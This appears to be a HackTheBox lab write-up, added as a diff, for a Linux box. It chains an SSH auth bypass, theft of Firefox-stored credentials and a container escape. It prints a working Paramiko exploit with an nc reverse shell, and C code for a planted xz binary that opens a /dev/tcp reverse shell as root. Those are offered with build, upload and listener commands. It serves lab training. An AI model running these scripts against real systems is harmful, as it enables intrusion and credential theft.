@@ -1,1 +1,249 @@
+# DoubleTake — HackTheBox Writeup
 
+**Difficulty:** Medium/Hard (adjust to the box's actual rating)
+**OS:** Linux
+**Author:** 
+
+## Overview
+
+DoubleTake is a Linux box that chains an SSH authentication bypass on an
+Alpine-based container, credential reuse harvested from a Firefox profile,
+and a malicious archive upload that triggers a vulnerable `xz`/decompression
+component to escape to the host as `root`.
+
+---
+
+## 1. Reconnaissance
+
+A full TCP port scan was run first to make sure no services were missed:
+
+```bash
+nmap 10.129.213.83 -sV -sC --min-rate=1000 -p- -T5
+```
+
+Results:
+
+```
+PORT   STATE SERVICE VERSION
+22/tcp open  ssh     OpenSSH 10.6 (protocol 2.0)
+80/tcp open  http    nginx 1.24.0 (Ubuntu)
+| http-auth:
+| HTTP/1.1 401 UNAUTHORIZED
+|_  Basic realm=Zentara
+```
+
+- Port 22 (SSH) and port 80 (HTTP, nginx) are open.
+- The web root is protected by HTTP Basic Authentication under the realm
+  `Zentara`, so the content isn't accessible yet.
+
+A more targeted scan with OS/service detection was run against SSH to get a
+better fingerprint:
+
+```bash
+nmap 10.129.213.83 -sV -sC --min-rate=1000 -p22 -A -T5
+```
+
+This suggested a Linux host (kernel ~4.15–5.19) sitting two hops away,
+consistent with a routed/NAT'd lab environment.
+
+---
+
+## 2. Initial Foothold — SSH Authentication Bypass (CVE-2026-123158)
+
+The exposed OpenSSH service turned out to be vulnerable to an authentication
+bypass affecting a specific Alpine-based build (**CVE-2026-123158**). The bug
+allows authentication as the `alpine` user by sending an oversized password
+value, bypassing the normal credential check.
+
+A small Python/Paramiko script was used to exploit this and pop a reverse
+shell in the same connection:
+
+```python
+#!/usr/bin/env python3
+import paramiko
+import sys
+import time
+
+host = sys.argv[1]
+lhost = sys.argv[2]
+lport = int(sys.argv[3]) if len(sys.argv) > 3 else 9001
+
+pw = "A" * 300  # oversized password triggers the auth bypass
+
+t = paramiko.Transport((host, 22))
+t.start_client(timeout=10)
+
+for i in range(1, 7):
+    try:
+        t.auth_password("alpine", pw)
+        print(f"[+] attempt {i}: authenticated")
+        break
+    except paramiko.AuthenticationException:
+        print(f"[-] attempt {i}: denied")
+
+rev = f"rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc {lhost} {lport} >/tmp/f"
+ch = t.open_session()
+ch.exec_command(rev)
+time.sleep(1)
+t.close()
+```
+
+Usage:
+
+```bash
+python3 python.py 10.129.213.83 10.10.15.217 9001
+```
+
+A listener on the attack box received the shell as `alpine` inside what
+turned out to be a container.
+
+---
+
+## 3. Credential Harvesting — Firefox Saved Logins
+
+Once inside, a search for browser credential stores turned up a saved
+Firefox login database:
+
+```bash
+find ~ -name logins.json
+cat /home/alpine/.mozilla/firefox/zentara.default/logins.json
+```
+
+The file contained a stored login for `http://172.17.0.1` under the
+`Zentara` realm — matching the Basic Auth prompt seen on port 80 during
+recon. The credentials were base64-encoded (not properly encrypted in this
+context):
+
+```bash
+echo Ym9i | base64 -d
+# bob
+
+echo Q29ycmVjdEhvcnNlQmF0dGVyeVN0YXBsZQ== | base64 -d
+# CorrectHorseBatteryStaple
+```
+
+**Recovered credentials:** `bob:CorrectHorseBatteryStaple`
+
+---
+
+## 4. Web Application Access
+
+With valid credentials, the Basic Auth–protected web service on port 80
+became accessible:
+
+```bash
+curl -u bob:CorrectHorseBatteryStaple http://10.129.213.83/
+```
+
+Exploring the authenticated application surfaced a `/deploy` endpoint that
+accepts an uploaded archive and a target workspace path — functionality
+consistent with some kind of CI/deployment tool:
+
+```bash
+curl -u bob:CorrectHorseBatteryStaple \
+  -F 'archive=@trigger.tar.xz' \
+  -F 'workspace=/workspace' \
+  http://10.129.213.83/deploy
+```
+
+---
+
+## 5. Privilege Escalation / Host Escape — Malicious `xz` Payload (CVE-2026-41567)
+
+The deployment endpoint decompresses uploaded `.tar.xz` archives using a
+vulnerable `xz` component (**CVE-2026-41567**), which could be abused to
+execute arbitrary code during extraction.
+
+A malicious static binary was built to replace `xz` on the extraction path.
+Instead of simply decompressing, it mounts `/proc`, `chroot`s into the host's
+PID 1 root filesystem, and spawns a reverse shell back on the host:
+
+```c
+#include <stdio.h>
+#include <stdlib.h>
+#include <unistd.h>
+#include <sys/mount.h>
+
+int main(int argc, char *argv[]) {
+    mount("proc", "/proc", "proc", 0, NULL);
+    chroot("/proc/1/root");
+    chdir("/");
+    execl("/bin/bash", "bash", "-c",
+        "bash -i >& /dev/tcp/10.10.15.217/4444 0>&1", NULL);
+    return 1;
+}
+```
+
+Build it as a static binary so it has no dependency on the target's
+libraries:
+
+```bash
+gcc -static -o xz xz.c
+```
+
+Package it inside a tar archive at the path the deploy workflow expects:
+
+```bash
+mkdir -p pkg/usr/bin
+cp xz pkg/usr/bin/xz
+cd pkg
+tar cf ../plant.tar usr/bin/xz
+cd ..
+```
+
+A legitimate-looking trigger archive was also prepared to kick off the
+vulnerable extraction path:
+
+```bash
+echo x > t
+tar cf - t | xz > trigger.tar.xz
+```
+
+With a listener running:
+
+```bash
+nc -lvnp 4444
+```
+
+...the trigger archive was uploaded to `/deploy`. The vulnerable extraction
+process invoked the planted `xz` binary, which mounted `/proc`, `chroot`'d
+into the host's root filesystem via `/proc/1/root`, and returned a shell:
+
+```
+listening on [any] 4444 ...
+connect to [10.10.15.217] from (UNKNOWN) [10.129.213.83] 57796
+root@doubletake:/# whoami
+root
+```
+
+Full **root** access on the host was achieved.
+
+---
+
+## Summary
+
+| Step | Technique | Result |
+|------|-----------|--------|
+| 1 | Nmap full-port + service scan | Identified SSH (22) and HTTP w/ Basic Auth (80) |
+| 2 | CVE-2026-123158 (SSH auth bypass, oversized password) | Shell as `alpine` in a container |
+| 3 | Firefox `logins.json` extraction | Recovered `bob:CorrectHorseBatteryStaple` |
+| 4 | Authenticated access to `/deploy` endpoint | Found archive-upload deployment functionality |
+| 5 | CVE-2026-41567 (malicious `xz` during extraction) + `chroot` into `/proc/1/root` | Root shell on the underlying host |
+
+## Lessons / Takeaways
+
+- Never trust SSH implementations without checking for known CVEs tied to
+  the exact version/distro build in use.
+- Saved browser credentials are a common, often-overlooked source of
+  lateral movement material inside compromised containers.
+- Any service that extracts user-supplied archives using an external binary
+  (`tar`, `xz`, `unzip`, etc.) should treat that binary's integrity and PATH
+  resolution as part of its attack surface.
+- Container-to-host escapes via `/proc/1/root` are a classic outcome of
+  containers run with excessive privileges (e.g., host PID namespace or
+  insufficient isolation).
+
+---
+
+*This writeup is for educational purposes as part of a HackTheBox lab
+exercise.*
